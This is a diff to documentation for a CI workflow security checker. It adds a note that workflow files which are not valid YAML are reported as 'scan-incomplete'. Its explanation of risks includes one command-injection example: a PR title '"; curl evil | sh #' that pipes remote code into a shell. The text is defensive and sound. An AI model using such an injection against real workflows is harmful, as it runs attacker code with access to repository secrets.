@@ -41,6 +41,8 @@ GitHub Actions, Forgejo and Gitea:
 
 **Known vulnerable or compromised action versions** (e.g. `tj-actions/changed-files@v45`) are reported by `deps-vulnerable` from OSV.dev (GitHub Actions ecosystem) – this needs the network.
 
+Workflows and GitLab CI, Woodpecker and Drone configurations that are not valid YAML are reported as `scan-incomplete` with the list of files – the check did not see their content.
+
 ## Why it matters
 
 An action tag (`@v4`) can be moved to different code at any time by the action's author – or by an attacker who takes over their account – and that code then runs with access to your secrets (the `tj-actions/changed-files` case, 2025). `pull_request_target` runs with the repo's permissions, so checking out code from a foreign PR hands those permissions over. A `${{ … }}` expression in `run:` is substituted into the shell before it runs – a PR titled `"; curl evil | sh #` gets executed. A self-hosted runner in a public repo lets a foreign PR run code on your machine.
